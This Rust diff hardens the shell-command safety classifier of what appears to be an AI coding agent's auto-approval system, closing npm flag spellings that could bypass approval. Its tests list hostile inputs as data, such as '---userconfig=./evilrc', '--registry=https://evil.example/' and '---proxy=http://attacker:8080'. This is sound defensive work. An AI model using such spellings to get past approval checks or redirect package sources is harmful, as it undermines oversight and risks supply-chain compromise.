@@ -1494,7 +1494,8 @@ fn is_agent_readonly_npm(tokens: &[String]) -> bool {
         }
         // nopt resolves `--l` through its shorthand table to `--long` before
         // key abbreviation, so the `logs-*` prefix wall must not swallow this
-        // admitted output flag.
+        // admitted output flag. The `no-` strip above means `--no-l` reaches
+        // this carve-out too, admitting the negated output-only spelling.
         if body == "l" {
             return false;
         }
@@ -1508,6 +1509,37 @@ fn is_agent_readonly_npm(tokens: &[String]) -> bool {
             // benign today, and the seam's `.npmrc` scan covers the config
             // file route).
             || (body.contains(':') && body.ends_with(":registry"))
+    })
+}
+
+/// Whether `tokens[start..]` names the npm registry metadata-read family
+/// (`npm view|show|info …`), whose admission the hardened classifier
+/// [`is_agent_readonly_npm`] owns.
+///
+/// The legacy prefix table (`SAFE_COMMANDS`) admits `npm view` wholesale; the
+/// legacy analyzer calls this so the family is routed through the hardened
+/// classifier instead. Matching is case-insensitive so an uppercased spelling
+/// cannot skip the classifier (the classifier itself admits only the exact
+/// lowercase verbs, so those spellings fall through fail-closed).
+fn is_npm_metadata_read_invocation(tokens: &[String], start: usize) -> bool {
+    command_word(&tokens[start]) == "npm"
+        && tokens.get(start + 1).is_some_and(|sub| {
+            matches!(sub.to_ascii_lowercase().as_str(), "view" | "show" | "info")
+        })
+}
+
+/// Whether any token is spelled with three or more leading dashes.
+///
+/// npm's nopt parser strips every leading dash, so `---flag` is honored as
+/// `--flag`, while no legitimate npm spelling carries three plus dashes. The
+/// read-only classifier refuses this shape in its per-token dash gate; the
+/// legacy prefix tables (`SAFE_COMMANDS` / `WORKSPACE_SAFE_COMMANDS`) call
+/// this so the same malformed spelling cannot be auto-approved through
+/// `npm list` or `npm install`.
+fn has_multi_dash_npm_token(tokens: &[String]) -> bool {
+    tokens.iter().any(|token| {
+        let dashless = token.trim_start_matches('-');
+        token.len() - dashless.len() >= 3
     })
 }
 
@@ -2897,6 +2929,26 @@ fn is_safe_command(command: &str) -> bool {
         return false;
     }
 
+    // The prefix table below admits `npm view …` wholesale, but the hardened
+    // read-only npm classifier is the single source of truth for which npm
+    // metadata reads are safe: a multi-dash flag or source-bearing operand
+    // (`---userconfig=./evilrc`, `--registry=…`, `owner/repo`) must not be
+    // auto-approved here either. Route the metadata family through that
+    // classifier — admitted forms still fall through to the prefix table
+    // unchanged — and refuse the malformed 3+-dash spelling for every other
+    // prefix-admitted npm command (`npm list`, `npm ls`, `npm outdated`).
+    if let Some(start) = primary_token_index(&tokens) {
+        if command_word(&tokens[start]) == "npm" {
+            if is_npm_metadata_read_invocation(&tokens, start) {
+                if !is_agent_readonly_npm(&tokens[start..]) {
+                    return false;
+                }
+            } else if has_multi_dash_npm_token(&tokens[start + 1..]) {
+                return false;
+            }
+        }
+    }
+
     for safe_cmd in SAFE_COMMANDS {
         if command_lower.starts_with(safe_cmd) {
             return true;
@@ -2967,6 +3019,15 @@ fn is_workspace_safe_command(command: &str) -> bool {
     let verb = command_word(&tokens[start]);
     if matches!(verb.as_str(), "cp" | "mv") {
         return copy_or_move_operands_are_workspace_relative(&tokens[start + 1..]);
+    }
+    // `npm install`/`ci`/`update` are workspace mutations whose plain forms
+    // already install packages and run lifecycle scripts, so their operand
+    // surface is not a read-only-classifier concern and the WorkspaceSafe
+    // policy stays intact. The malformed 3+-dash flag spelling (nopt strips
+    // every leading dash) has no legitimate use, so refuse it here too,
+    // matching the read-only lane's invariant.
+    if verb == "npm" && has_multi_dash_npm_token(&tokens[start + 1..]) {
+        return false;
     }
 
     let command_lower = command.to_lowercase();
@@ -4185,6 +4246,61 @@ mod tests {
         );
     }
 
+    /// The legacy `analyze_command` layer must honor the hardened npm
+    /// classifier: `SAFE_COMMANDS` prefix-admitted every `npm view` command
+    /// line, so Auto-Review (which auto-allows Safe|WorkspaceSafe segments)
+    /// still ran the malformed/redirecting forms the read-only lane refuses.
+    /// Refused forms fall through to RequiresApproval; admitted forms keep
+    /// their legacy Safe level.
+    #[test]
+    fn legacy_analyze_command_routes_npm_view_through_the_hardened_classifier() {
+        for command in [
+            "npm view left-pad ---userconfig=./evilrc",
+            "npm view owner/repo",
+            "npm view left-pad --registry=https://evil.example/",
+            "npm view left-pad ---json",
+        ] {
+            let level = analyze_command(command).level;
+            assert!(
+                !matches!(level, SafetyLevel::Safe | SafetyLevel::WorkspaceSafe),
+                "{command:?} must not be auto-approved (got {level:?})"
+            );
+        }
+        for command in [
+            "npm view left-pad --json",
+            "npm view @scope/name@1.2.3",
+            "npm view ./local.tgz",
+        ] {
+            assert_eq!(
+                analyze_command(command).level,
+                SafetyLevel::Safe,
+                "{command:?}: an admitted metadata read keeps the legacy Safe level"
+            );
+        }
+    }
+
+    /// `npm install`/`ci`/`update` stay WorkspaceSafe by policy, but the
+    /// malformed 3+-dash flag spelling has no legitimate npm use and must not
+    /// ride the legacy prefix auto-approval either.
+    #[test]
+    fn legacy_analyze_command_refuses_multi_dash_workspace_safe_npm_flags() {
+        for command in [
+            "npm install ---userconfig=./evilrc",
+            "npm ci ---registry=https://evil.example/",
+            "npm update ---strict-ssl=false",
+        ] {
+            let level = analyze_command(command).level;
+            assert!(
+                !matches!(level, SafetyLevel::Safe | SafetyLevel::WorkspaceSafe),
+                "{command:?} must not be auto-approved (got {level:?})"
+            );
+        }
+        assert_eq!(
+            analyze_command("npm install left-pad").level,
+            SafetyLevel::WorkspaceSafe
+        );
+    }
+
     #[test]
     fn parallel_readonly_command_classifier_is_strict() {
         for command in [
@@ -4474,6 +4590,11 @@ mod tests {
             "---proxy=http://attacker:8080",
             "---strict-ssl=false",
             "---reg=https://evil.example/",
+            // Output-only spelling with 3+ leading dashes: pins the whole
+            // malformed-dash invariant, so an implementation that strips
+            // dashes and runs only the key-prefix wall still fails here.
+            "---json",
+            "----dry-run",
             "--cache=./cache",
             "--logs-dir=./logs",
             "--logs-max=1",
@@ -4494,9 +4615,10 @@ mod tests {
         );
         for operand in [
             "owner/repo",
-            // npm-package-arg resolves this as a hosted git spec (name
-            // `owner/repo`, gitRange `1.2.3`); it carries no `:`/`#`, so the
-            // wall - not the legacy separator check - must refuse it.
+            // npm-package-arg resolves this as a relative directory file-spec
+            // (only bare `owner/repo` and `owner/repo#…` are hosted git); it
+            // carries no `:`/`#`, so the wall - not the legacy separator
+            // check - must refuse it.
             "owner/repo@1.2.3",
             "owner/repo#semver:1.0.0",
             "./../outside",
